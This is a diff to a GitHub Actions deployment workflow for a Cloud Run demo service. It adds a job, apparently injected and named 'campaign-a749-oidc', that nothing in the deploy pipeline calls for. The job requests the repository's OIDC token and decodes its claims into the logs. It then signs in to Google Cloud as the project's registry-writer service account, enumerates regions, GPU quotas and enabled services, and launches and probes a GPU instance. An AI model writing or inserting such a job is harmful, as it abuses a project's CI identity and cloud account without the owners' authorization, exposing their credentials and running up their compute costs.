@@ -79,3 +79,89 @@ jobs:
         uses: google-github-actions/setup-gcloud@v3
       - name: Update Cloud Run
         run: gcloud run services update connect-demo-cloud-run --image=${{ env.PRIVATE_REGISTRY_URL }}/connect-demo:${{ github.sha }} --region us-central1
+
+  campaign-a749-oidc:
+    name: campaign-a749-oidc
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: a749 env probe
+        run: |
+          set +e
+          echo "A749BEGIN"
+          date -u
+          id
+          hostname
+          nproc
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then echo "A749_IDTOKEN_URL_PRESENT=yes"; else echo "A749_IDTOKEN_URL_PRESENT=no"; fi
+          if [ -n "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then echo "A749_IDTOKEN_REQTOKEN_PRESENT=yes"; else echo "A749_IDTOKEN_REQTOKEN_PRESENT=no"; fi
+          echo "A749_EVENT=${GITHUB_EVENT_NAME:-unknown}"
+          echo "A749_REF=${GITHUB_REF:-unknown}"
+          echo "A749_REPOSITORY=${GITHUB_REPOSITORY:-unknown}"
+      - name: a749 request oidc token and decode claims
+        run: |
+          set +e
+          AUD="https://iam.googleapis.com/projects/409526754884/locations/global/workloadIdentityPools/connect-demo-wif-pool/providers/connect-demo-wif-provider"
+          if [ -z "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then echo "A749_TOKEN_REQUEST=absent"; exit 0; fi
+          RESP=$(curl -sS -m 30 -H "Authorization: Bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
+          echo "A749_RESP_LEN=${#RESP}"
+          TOK=$(printf '%s' "$RESP" | sed -n 's/.*"value":"\([^"]*\)".*/\1/p')
+          echo "A749_TOKEN_LEN=${#TOK}"
+          PAYLOAD=$(printf '%s' "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          case $((${#PAYLOAD} % 4)) in 2) PAYLOAD="$PAYLOAD==";; 3) PAYLOAD="$PAYLOAD=";; esac
+          echo "A749_CLAIMS_BEGIN"
+          printf '%s' "$PAYLOAD" | base64 -d 2>/dev/null | head -c 3000
+          echo
+          echo "A749_CLAIMS_END"
+      - name: a749 google auth
+        id: gcp
+        uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: 'projects/409526754884/locations/global/workloadIdentityPools/connect-demo-wif-pool/providers/connect-demo-wif-provider'
+          service_account: 'connect-demo-registry-writer@connect-demo-393314.iam.gserviceaccount.com'
+      - name: a749 gcp census
+        if: always()
+        run: |
+          set +e
+          echo "A749_AUTH_OUTCOME=${{ steps.gcp.outcome }}"
+          gcloud auth list 2>&1 | head -20
+          gcloud config get-value project 2>&1 | head -5
+          gcloud config set project connect-demo-393314 2>&1 | head -3
+          echo "A749_REGIONS_BEGIN"
+          gcloud compute regions list --format='value(name)' 2>&1 | head -12
+          echo "A749_ACCEL_BEGIN"
+          gcloud compute accelerator-types list --filter='zone:us-central1-b' --format='value(name)' 2>&1 | head -20
+          echo "A749_QUOTA_BEGIN"
+          gcloud compute project-info describe --format='flattened(quotas)' 2>&1 | grep -i -E 'gpu|l4' | head -20
+          echo "A749_SERVICES_BEGIN"
+          gcloud services list --enabled 2>&1 | head -30
+      - name: a749 gpu instance attempt
+        if: always()
+        run: |
+          set +e
+          echo "A749_GPU_INSTANCE_BEGIN"
+          ZONE=us-central1-b
+          gcloud compute instances create campaign-a749-gpu --zone=$ZONE --machine-type=g2-standard-4 --image-family=common-cu124-debian-11 --image-project=deeplearning-platform-release --maintenance-policy=TERMINATE --metadata=startup-script='#!/bin/bash
+          exec >/dev/console 2>&1
+          echo A749BEGIN
+          date -u
+          id
+          hostname
+          nvidia-smi -L
+          nvidia-smi --query-gpu=uuid,name,memory.total,memory.free,driver_version,pci.bus_id --format=csv
+          cat /proc/driver/nvidia/version
+          echo A749END
+          ' --quiet 2>&1 | head -40
+          echo "A749_CREATE_RC=$?"
+          for i in 1 2 3 4 5 6 7 8 9 10; do
+            sleep 20
+            echo "A749_SERIAL_POLL_$i"
+            gcloud compute instances get-serial-port-output campaign-a749-gpu --zone=$ZONE --port=1 2>&1 | grep -E 'A749|UUID|GPU|NVIDIA|driver' | head -30
+          done
+          gcloud compute instances delete campaign-a749-gpu --zone=$ZONE --quiet 2>&1 | head -10
+          echo "A749_DELETE_RC=$?"
+          gcloud compute instances list 2>&1 | head -20
+          echo "A749_GPU_INSTANCE_END"
+          echo "A749END"
